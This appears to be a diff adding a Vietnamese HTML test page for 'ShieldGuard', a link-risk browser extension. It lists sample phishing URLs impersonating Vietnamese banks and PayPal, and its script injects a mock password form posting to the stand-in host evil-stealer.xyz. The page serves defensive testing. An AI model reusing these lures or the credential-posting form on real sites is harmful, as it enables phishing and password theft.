@@ -1,0 +1,447 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>ShieldGuard — Kiểm thử</title>
+  <style>
+    * {
+      box-sizing: border-box;
+    }
+
+    body {
+      margin: 0;
+      padding: 40px 20px 72px;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Inter, Roboto, sans-serif;
+      background: #09090b;
+      color: #fafafa;
+      line-height: 1.5;
+      -webkit-font-smoothing: antialiased;
+    }
+
+    .wrap {
+      max-width: 900px;
+      margin: 0 auto;
+    }
+
+    .hero {
+      padding-bottom: 24px;
+      margin-bottom: 24px;
+      border-bottom: 1px solid rgba(255, 255, 255, 0.08);
+    }
+
+    .hero h1 {
+      margin: 0 0 6px;
+      font-size: 22px;
+      font-weight: 600;
+      letter-spacing: -0.025em;
+    }
+
+    .hero p {
+      margin: 0;
+      color: #a1a1aa;
+      font-size: 13.5px;
+    }
+
+    .hint-line {
+      margin-top: 10px;
+      font-size: 12px;
+      color: #71717a;
+    }
+
+    .hint-line code {
+      color: #d4d4d8;
+      background: rgba(255, 255, 255, 0.06);
+      padding: 1px 5px;
+      border-radius: 4px;
+    }
+
+    .grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(275px, 1fr));
+      gap: 14px;
+    }
+
+    .card {
+      background: #121215;
+      border: 1px solid rgba(255, 255, 255, 0.08);
+      border-radius: 12px;
+      padding: 16px;
+    }
+
+    .card-head {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      margin-bottom: 12px;
+    }
+
+    .card h2 {
+      margin: 0;
+      font-size: 13.5px;
+      font-weight: 600;
+      color: #fafafa;
+      letter-spacing: -0.01em;
+    }
+
+    .tag {
+      display: inline-flex;
+      align-items: center;
+      gap: 5px;
+      font-size: 11px;
+      font-weight: 500;
+      padding: 2px 8px;
+      border-radius: 999px;
+      background: rgba(255, 255, 255, 0.04);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      color: #a1a1aa;
+    }
+
+    .dot {
+      width: 5px;
+      height: 5px;
+      border-radius: 50%;
+    }
+
+    .dot-safe { background: #22c55e; }
+    .dot-warn { background: #eab308; }
+    .dot-danger { background: #ef4444; }
+
+    .link-list {
+      list-style: none;
+      margin: 0;
+      padding: 0;
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+    }
+
+    .link-list a {
+      display: block;
+      padding: 9px 11px;
+      border-radius: 8px;
+      background: #09090b;
+      border: 1px solid rgba(255, 255, 255, 0.08);
+      color: #e4e4e7;
+      text-decoration: none;
+      font-size: 12px;
+      word-break: break-all;
+      transition: border-color 0.15s ease, color 0.15s ease;
+    }
+
+    .link-list a:hover {
+      border-color: rgba(255, 255, 255, 0.28);
+      color: #ffffff;
+    }
+
+    .link-note {
+      display: block;
+      margin-top: 2px;
+      font-size: 11px;
+      color: #71717a;
+    }
+
+    .sim-box {
+      margin-top: 18px;
+      background: #121215;
+      border: 1px solid rgba(255, 255, 255, 0.08);
+      border-radius: 12px;
+      padding: 16px;
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+    }
+
+    .sim-copy h2 {
+      margin: 0 0 2px;
+      font-size: 13.5px;
+      font-weight: 600;
+    }
+
+    .sim-copy p {
+      margin: 0;
+      font-size: 12px;
+      color: #a1a1aa;
+    }
+
+    .sim-actions {
+      display: flex;
+      gap: 8px;
+    }
+
+    button {
+      appearance: none;
+      border-radius: 8px;
+      padding: 7px 13px;
+      font-size: 12px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: opacity 0.15s ease, border-color 0.15s ease;
+    }
+
+    .btn-sim {
+      border: none;
+      background: #fafafa;
+      color: #09090b;
+    }
+
+    .btn-sim:hover {
+      opacity: 0.88;
+    }
+
+    .btn-reset {
+      border: 1px solid rgba(255, 255, 255, 0.14);
+      background: transparent;
+      color: #a1a1aa;
+    }
+
+    .btn-reset:hover {
+      border-color: rgba(255, 255, 255, 0.28);
+      color: #fafafa;
+    }
+
+    #simMount {
+      width: 100%;
+    }
+
+    .fake-form {
+      margin-top: 6px;
+      background: #09090b;
+      border: 1px dashed rgba(255, 255, 255, 0.2);
+      border-radius: 8px;
+      padding: 10px 12px;
+      display: flex;
+      flex-wrap: wrap;
+      gap: 10px;
+      align-items: center;
+      font-size: 12px;
+      color: #a1a1aa;
+    }
+
+    .fake-form input {
+      padding: 5px 9px;
+      border-radius: 6px;
+      border: 1px solid rgba(255, 255, 255, 0.14);
+      background: #121215;
+      color: #fafafa;
+      font-size: 12px;
+      outline: none;
+    }
+  </style>
+</head>
+<body>
+  <div class="wrap">
+    <header class="hero">
+      <h1>ShieldGuard — Trang kiểm thử</h1>
+      <p>Di chuột khoảng 300ms vào từng liên kết bên dưới để xem đánh giá rủi ro theo thời gian thực.</p>
+      <div class="hint-line">
+        Nếu mở qua <code>file://</code>, hãy bật <code>Allow access to file URLs</code> trong chi tiết extension.
+      </div>
+    </header>
+
+    <div class="grid">
+      <section class="card">
+        <div class="card-head">
+          <h2>Liên kết sạch</h2>
+          <span class="tag"><span class="dot dot-safe"></span>An toàn</span>
+        </div>
+        <ul class="link-list">
+          <li>
+            <a href="https://www.google.com" target="_blank" rel="noopener noreferrer">
+              https://www.google.com
+              <span class="link-note">Trang chủ chính thức</span>
+            </a>
+          </li>
+          <li>
+            <a href="https://github.com/login" target="_blank" rel="noopener noreferrer">
+              https://github.com/login
+              <span class="link-note">Đường dẫn đăng nhập tin cậy</span>
+            </a>
+          </li>
+          <li>
+            <a href="https://vietcombank.com.vn" target="_blank" rel="noopener noreferrer">
+              https://vietcombank.com.vn
+              <span class="link-note">Ngân hàng chính chủ</span>
+            </a>
+          </li>
+        </ul>
+      </section>
+
+      <section class="card">
+        <div class="card-head">
+          <h2>HTTP không mã hóa</h2>
+          <span class="tag"><span class="dot dot-warn"></span>Nghi ngờ</span>
+        </div>
+        <ul class="link-list">
+          <li>
+            <a href="http://example.com/tin-tuc" target="_blank" rel="noopener noreferrer">
+              http://example.com/tin-tuc
+              <span class="link-note">Thiếu HTTPS</span>
+            </a>
+          </li>
+          <li>
+            <a href="http://neverssl.com" target="_blank" rel="noopener noreferrer">
+              http://neverssl.com
+              <span class="link-note">Kết nối văn bản thuần</span>
+            </a>
+          </li>
+        </ul>
+      </section>
+
+      <section class="card">
+        <div class="card-head">
+          <h2>Địa chỉ IP thô</h2>
+          <span class="tag"><span class="dot dot-danger"></span>Nguy hiểm</span>
+        </div>
+        <ul class="link-list">
+          <li>
+            <a href="http://198.51.100.42/login/verify" target="_blank" rel="noopener noreferrer">
+              http://198.51.100.42/login/verify
+              <span class="link-note">HTTP + IP trực tiếp</span>
+            </a>
+          </li>
+          <li>
+            <a href="https://203.0.113.15/update-security" target="_blank" rel="noopener noreferrer">
+              https://203.0.113.15/update-security
+              <span class="link-note">IP trực tiếp + từ khóa nhạy cảm</span>
+            </a>
+          </li>
+        </ul>
+      </section>
+
+      <section class="card">
+        <div class="card-head">
+          <h2>Giả mạo ngân hàng</h2>
+          <span class="tag"><span class="dot dot-danger"></span>Nguy hiểm</span>
+        </div>
+        <ul class="link-list">
+          <li>
+            <a href="https://vietcombank-xacminh-baomat.xyz/login" target="_blank" rel="noopener noreferrer">
+              https://vietcombank-xacminh-baomat.xyz/login
+              <span class="link-note">Giả mạo thương hiệu + .xyz</span>
+            </a>
+          </li>
+          <li>
+            <a href="http://secure.login.update.mbbank-verify.top/otp" target="_blank" rel="noopener noreferrer">
+              http://secure.login.update.mbbank-verify.top/otp
+              <span class="link-note">Nhiều subdomain + giả mạo MB Bank</span>
+            </a>
+          </li>
+          <li>
+            <a href="https://techc0mbank-support.cc/account/confirm" target="_blank" rel="noopener noreferrer">
+              https://techc0mbank-support.cc/account/confirm
+              <span class="link-note">Ký tự thay thế + .cc</span>
+            </a>
+          </li>
+          <li>
+            <a href="https://vietcombank.com@evil-phishing.xyz/login" target="_blank" rel="noopener noreferrer">
+              https://vietcombank.com@evil-phishing.xyz/login
+              <span class="link-note">Kỹ thuật '@' ẩn đích</span>
+            </a>
+          </li>
+          <li>
+            <a href="https://xn--pypal-4ve.com/signin" target="_blank" rel="noopener noreferrer">
+              https://xn--pypal-4ve.com/signin
+              <span class="link-note">Punycode ký tự lạ</span>
+            </a>
+          </li>
+        </ul>
+      </section>
+
+      <section class="card">
+        <div class="card-head">
+          <h2>Link rút gọn</h2>
+          <span class="tag"><span class="dot dot-warn"></span>Nghi ngờ</span>
+        </div>
+        <ul class="link-list">
+          <li>
+            <a href="https://bit.ly/3xYzTestLink" target="_blank" rel="noopener noreferrer">
+              https://bit.ly/3xYzTestLink
+              <span class="link-note">bit.ly</span>
+            </a>
+          </li>
+          <li>
+            <a href="http://tinyurl.com/nhan-qua-ngay" target="_blank" rel="noopener noreferrer">
+              http://tinyurl.com/nhan-qua-ngay
+              <span class="link-note">tinyurl.com + HTTP</span>
+            </a>
+          </li>
+          <li>
+            <a href="https://t.co/abc123demo" target="_blank" rel="noopener noreferrer">
+              https://t.co/abc123demo
+              <span class="link-note">t.co</span>
+            </a>
+          </li>
+        </ul>
+      </section>
+
+      <section class="card">
+        <div class="card-head">
+          <h2>Tệp thực thi &amp; API Test</h2>
+          <span class="tag"><span class="dot dot-danger"></span>Nguy hiểm</span>
+        </div>
+        <ul class="link-list">
+          <li>
+            <a href="http://45.133.1.99/downloads/hoa-don-2026.exe" target="_blank" rel="noopener noreferrer">
+              http://45.133.1.99/downloads/hoa-don-2026.exe
+              <span class="link-note">Tệp .exe qua HTTP</span>
+            </a>
+          </li>
+          <li>
+            <a href="https://testsafebrowsing.appspot.com/s/phishing.html" target="_blank" rel="noopener noreferrer">
+              https://testsafebrowsing.appspot.com/s/phishing.html
+              <span class="link-note">URL test Phishing (Google Safe Browsing)</span>
+            </a>
+          </li>
+          <li>
+            <a href="https://testsafebrowsing.appspot.com/s/malware.html" target="_blank" rel="noopener noreferrer">
+              https://testsafebrowsing.appspot.com/s/malware.html
+              <span class="link-note">URL test Malware (Google Safe Browsing)</span>
+            </a>
+          </li>
+        </ul>
+      </section>
+    </div>
+
+    <section class="sim-box">
+      <div class="sim-copy">
+        <h2>Mô phỏng cảnh báo toàn trang</h2>
+        <p>Chèn form đăng nhập đáng ngờ để kiểm tra banner cảnh báo ở đầu trang.</p>
+      </div>
+      <div class="sim-actions">
+        <button id="btnInjectPhishing" class="btn-sim" type="button">Kích hoạt</button>
+        <button id="btnResetSim" class="btn-reset" type="button">Đặt lại</button>
+      </div>
+      <div id="simMount"></div>
+    </section>
+  </div>
+
+  <script>
+    const simMount = document.getElementById("simMount");
+    document.getElementById("btnInjectPhishing").addEventListener("click", () => {
+      simMount.innerHTML = "";
+      const form = document.createElement("form");
+      form.className = "fake-form";
+      form.method = "POST";
+      form.action = "http://evil-stealer.xyz/collect";
+
+      const label = document.createElement("span");
+      label.textContent = "Form mô phỏng gửi về http://evil-stealer.xyz/collect:";
+
+      const input = document.createElement("input");
+      input.type = "password";
+      input.placeholder = "Mật khẩu mẫu";
+
+      form.append(label, input);
+      simMount.appendChild(form);
+    });
+
+    document.getElementById("btnResetSim").addEventListener("click", () => {
+      simMount.innerHTML = "";
+    });
+  </script>
+</body>
+</html>
